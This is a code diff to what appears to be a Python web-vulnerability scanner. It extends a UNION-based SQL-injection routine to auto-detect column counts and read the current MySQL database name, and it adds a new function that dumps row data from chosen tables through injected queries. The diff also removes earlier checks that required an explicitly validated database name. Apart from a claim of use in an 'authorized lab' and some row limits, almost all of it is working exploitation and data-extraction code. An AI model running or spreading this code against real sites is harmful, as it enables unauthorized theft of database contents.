@@ -490,12 +490,12 @@ def _decode_mysql_hex_list(raw: str, limit: int) -> tuple[str, ...]:
 
 def enumerate_mysql_metadata(
     url: str, parameter: str, request: Callable[[str], ScannerObservation], *,
-    union_columns: int, database_name: str, table_name: str | None = None,
+    union_columns: int | None = None, database_name: str | None = None,
+    table_name: str | None = None,
     payload_callback: Callable[[str, str, int, int], None] | None = None,
+    include_schemas: bool = True, include_tables: bool = True,
 ) -> MySQLMetadataResult:
-    """Explicitly enumerate bounded MySQL information_schema metadata only."""
-    if not isinstance(database_name, str) or not re.fullmatch(r"[A-Za-z0-9_$.-]{1,64}", database_name):
-        raise ValueError("Select a validated database name before metadata enumeration.")
+    """Automatically infer a usable UNION shape and enumerate bounded MySQL metadata."""
     if table_name is not None and (
         not isinstance(table_name, str) or not table_name or len(table_name.encode("utf-8")) > 64
     ):
@@ -505,8 +505,28 @@ def enumerate_mysql_metadata(
     if selected is None:
         raise ValueError("Selected parameter is absent from URL.")
     context = classify_parameter_context(parameter, selected)
-    if not 1 <= union_columns <= MAX_UNION_COLUMNS:
-        raise ValueError("UNION column count is outside the supported bound.")
+
+    def report(value: str, repetition: int, observation: ScannerObservation) -> None:
+        if payload_callback is not None:
+            payload_callback("enumeration", value, repetition, observation.status_code)
+
+    if union_columns is None:
+        canary = _MARKER
+        for count in range(1, MAX_UNION_COLUMNS + 1):
+            probe = _mysql_metadata_union_value(selected, context, f"'{canary}'", count)
+            first = request(_make_url(url, parameter, probe))
+            report(probe, count * 2 - 1, first)
+            second = request(_make_url(url, parameter, probe))
+            report(probe, count * 2, second)
+            if (
+                first.status_code == second.status_code
+                and _union_marker_is_query_result(first, probe)
+                and _union_marker_is_query_result(second, probe)
+            ):
+                union_columns = count
+                break
+    if not isinstance(union_columns, int) or isinstance(union_columns, bool) or not 1 <= union_columns <= MAX_UNION_COLUMNS:
+        raise ValueError("No repeatable UNION query result was verified; metadata enumeration is inconclusive.")
 
     def run_query(label: str, marker: str, expression: str, repetition: int) -> str:
         value = _mysql_metadata_union_value(selected, context, expression, union_columns)
@@ -523,6 +543,20 @@ def enumerate_mysql_metadata(
             raise ValueError(f"MySQL {label} metadata was not repeatable; result is inconclusive.")
         return extracted_values[0]
 
+    if database_name is None:
+        database_expression = "CONCAT('SWARM_DATABASE_BEGIN:',HEX(DATABASE()),':SWARM_DATABASE_END')"
+        database_payload = _mysql_metadata_union_value(selected, context, database_expression, union_columns)
+        database_observations = []
+        for attempt in (1, 2):
+            observation = request(_make_url(url, parameter, database_payload))
+            report(database_payload, attempt, observation)
+            database_observations.append(_mysql_database_result_value(observation, database_payload))
+        if database_observations[0] is None or database_observations[0] != database_observations[1]:
+            raise ValueError("Current database could not be validated from repeatable query output.")
+        database_name = database_observations[0]
+    if not isinstance(database_name, str) or not database_name or len(database_name.encode("utf-8")) > 64 or any(ord(c) < 32 for c in database_name):
+        raise ValueError("Current database identifier is invalid or unavailable.")
+
     database_hex = database_name.encode("utf-8").hex()
     schemas_expr = (
         "CONCAT('SWARM_SCHEMAS:',COALESCE((SELECT GROUP_CONCAT(HEX(schema_name) "
@@ -536,10 +570,12 @@ def enumerate_mysql_metadata(
         f"FROM information_schema.tables WHERE table_schema=0x{database_hex} "
         "ORDER BY table_name LIMIT 100) AS swarm_table_rows),''))"
     )
-    schema_raw = run_query("schema", "SWARM_SCHEMAS:", schemas_expr, 1)
-    tables_raw = run_query("table", "SWARM_TABLES:", tables_expr, 3)
-    schemas = _decode_mysql_hex_list(schema_raw, 50)
-    tables = _decode_mysql_hex_list(tables_raw, 100)
+    schemas = _decode_mysql_hex_list(
+        run_query("schema", "SWARM_SCHEMAS:", schemas_expr, 1), 50
+    ) if include_schemas else ()
+    tables = _decode_mysql_hex_list(
+        run_query("table", "SWARM_TABLES:", tables_expr, 3), 100
+    ) if include_tables else ()
 
     columns: tuple[tuple[str, str], ...] = ()
     if table_name is not None:
@@ -572,6 +608,85 @@ def enumerate_mysql_metadata(
             ),
         ),
     )
+
+
+def dump_mysql_table_data(
+    url: str, parameter: str, request: Callable[[str], ScannerObservation], *,
+    database_name: str, table_name: str, columns: tuple[str, ...],
+    union_columns: int | None = None, max_rows: int = 50,
+    payload_callback: Callable[[str, str, int, int], None] | None = None,
+) -> tuple[tuple[str, ...], ...]:
+    """Retrieve a bounded sample from explicitly selected columns in an authorized lab."""
+    if not database_name or len(database_name.encode("utf-8")) > 64 or any(ord(c) < 32 for c in database_name):
+        raise ValueError("Invalid selected database.")
+    if not table_name or len(table_name.encode("utf-8")) > 64:
+        raise ValueError("Invalid selected table.")
+    if not isinstance(columns, tuple) or not 1 <= len(columns) <= 5:
+        raise ValueError("Select between one and five columns.")
+    if any(not isinstance(name, str) or not name or len(name.encode("utf-8")) > 64 for name in columns):
+        raise ValueError("Invalid selected column.")
+    if not isinstance(max_rows, int) or isinstance(max_rows, bool) or not 1 <= max_rows <= 50:
+        raise ValueError("Dump row limit must be between 1 and 50.")
+    pairs = parse_qsl(urlsplit(url).query, keep_blank_values=True, max_num_fields=256)
+    selected = next((value for name, value in pairs if name == parameter), None)
+    if selected is None:
+        raise ValueError("Selected parameter is absent from URL.")
+    context = classify_parameter_context(parameter, selected)
+    if union_columns is None:
+        marker = _MARKER
+        for count in range(1, MAX_UNION_COLUMNS + 1):
+            probe = _mysql_metadata_union_value(selected, context, f"'{marker}'", count)
+            first = request(_make_url(url, parameter, probe))
+            second = request(_make_url(url, parameter, probe))
+            if (_union_marker_is_query_result(first, probe) and _union_marker_is_query_result(second, probe)
+                    and first.status_code == second.status_code):
+                union_columns = count
+                break
+    if not isinstance(union_columns, int) or isinstance(union_columns, bool) or not 1 <= union_columns <= MAX_UNION_COLUMNS:
+        raise ValueError("No repeatable UNION query result was verified.")
+
+    def ident(name: str) -> str:
+        return chr(96) + name.replace(chr(96), chr(96) * 2) + chr(96)
+
+    selected_expr = ",".join(
+        f"COALESCE(CAST({ident(name)} AS CHAR),'[NULL]')" for name in columns
+    )
+    table_ref = f"{ident(database_name)}.{ident(table_name)}"
+    rows = []
+    for offset in range(max_rows):
+        expression = (
+            "CONCAT('SWARM_DUMP_BEGIN:',COALESCE((SELECT "
+            f"HEX(CONCAT_WS(0x1f,{selected_expr})) FROM {table_ref} "
+            f"LIMIT {offset},1),'NO_ROW'),':SWARM_DUMP_END')"
+        )
+        value = _mysql_metadata_union_value(selected, context, expression, union_columns)
+        repeated_rows = []
+        for repetition in (1, 2):
+            observation = request(_make_url(url, parameter, value))
+            if payload_callback is not None:
+                payload_callback("dump", value, offset * 2 + repetition, observation.status_code)
+            raw = _mysql_metadata_value(observation, "SWARM_DUMP_BEGIN:", value)
+            if raw is None or ":SWARM_DUMP_END" not in raw:
+                raise ValueError("Selected data could not be extracted; result is inconclusive.")
+            encoded = raw.split(":SWARM_DUMP_END", 1)[0]
+            if encoded == "NO_ROW":
+                repeated_rows.append(None)
+                continue
+            if not re.fullmatch(r"(?:[0-9a-fA-F]{2})+", encoded) or len(encoded) > 8192:
+                raise ValueError("Dump row exceeded the safe decoding limit or was malformed.")
+            try:
+                fields = bytes.fromhex(encoded).decode("utf-8").split("\x1f")
+            except (ValueError, UnicodeDecodeError) as exc:
+                raise ValueError("Dump result could not be decoded safely.") from exc
+            if len(fields) != len(columns) or any(len(field) > 4096 for field in fields):
+                raise ValueError("Dump row shape or field size was invalid.")
+            repeated_rows.append(tuple(fields))
+        if repeated_rows[0] != repeated_rows[1]:
+            raise ValueError("Dump result was not repeatable; extraction is inconclusive.")
+        if repeated_rows[0] is None:
+            break
+        rows.append(repeated_rows[0])
+    return tuple(rows)
 
 
 def assess_post_parameter(
